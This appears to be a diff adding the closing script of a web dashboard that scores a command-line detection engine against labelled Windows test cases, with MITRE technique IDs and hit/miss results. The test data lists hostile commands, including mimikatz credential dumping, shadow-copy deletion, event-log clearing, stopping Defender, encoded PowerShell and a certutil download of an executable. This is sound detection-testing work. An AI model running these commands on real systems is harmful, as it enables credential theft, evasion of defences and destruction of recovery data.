+const TESTS = [["attack", "powershell -enc dwBoAG8AYQBtAGkA", "CRITICAL", "T1059.001", "TP"], ["attack", "powershell -ExecutionPolicy Bypass -File update.ps1", "CRITICAL", "T1059.001", "TP"], ["attack", "powershell -WindowStyle Hidden -Command Get-Process", "CRITICAL", "T1059.001", "TP"], ["attack", "mimikatz.exe privilege::debug", "CRITICAL", "T1003", "TP"], ["attack", "wevtutil cl Security", "CRITICAL", "T1070.001", "TP"], ["attack", "vssadmin delete shadows /all /quiet", "CRITICAL", "T1490", "TP"], ["attack", "sc stop WinDefend", "CRITICAL", "T1562.001", "TP"], ["attack", "cmd.exe /c type C:\\Users\\Public\\decoy_passwords.txt", "CRITICAL", "T1005", "TP"], ["attack", "powershell -e dwBoAG8AYQBtAGkA", "INFO", "", "FN"], ["attack", "certutil -urlcache -f http://example.com/a.exe a.exe", "INFO", "", "FN"], ["attack", "net user testuser Passw0rd! /add", "INFO", "", "FN"], ["attack", "schtasks /create /tn upd /tr calc.exe /sc onlogon", "INFO", "", "FN"], ["normal", "whoami", "INFO", "", "TN"], ["normal", "ipconfig /all", "INFO", "", "TN"], ["normal", "notepad.exe notes.txt", "INFO", "", "TN"], ["normal", "tasklist", "INFO", "", "TN"], ["normal", "ping example.com", "INFO", "", "TN"], ["normal", "vssadmin list shadows", "CRITICAL", "T1490", "FP"], ["normal", "notepad.exe how_to_bypass_traffic.txt", "CRITICAL", "T1218", "FP"], ["normal", "wevtutil el", "INFO", "", "TN"]];
+const LABEL = { TP:["Detected","#34d399"], TN:["Correctly ignored","#34d399"], FN:["Missed","#f87171"], FP:["False alarm","#fbbf24"] };
+const n = k => TESTS.filter(r => r[4] === k).length;
+$("test-summary").innerHTML = `<b>Attacks detected:</b> ${n("TP")}/${n("TP")+n("FN")} &nbsp; <b>False alarms:</b> ${n("FP")}/${n("FP")+n("TN")} &nbsp; <span style="color:var(--muted);">Command text checked against the rules; nothing executed.</span>`;
+$("test-body").innerHTML = TESTS.map(r => `<tr><td>${esc(r[0])}</td><td style="white-space:normal;overflow-wrap:anywhere;">${esc(r[1])}</td><td>${chip(r[2])}</td><td>${esc(r[3]) || "-"}</td><td style="color:${LABEL[r[4]][1]};"><b>${LABEL[r[4]][0]}</b></td></tr>`).join("");
+const tick = () => $("clock").textContent = new Date().toLocaleString();
+tick(); setInterval(tick, 1000);
+render(); sync(); setInterval(sync, 15000);
+})();
+</script>
+</body>
+</html>
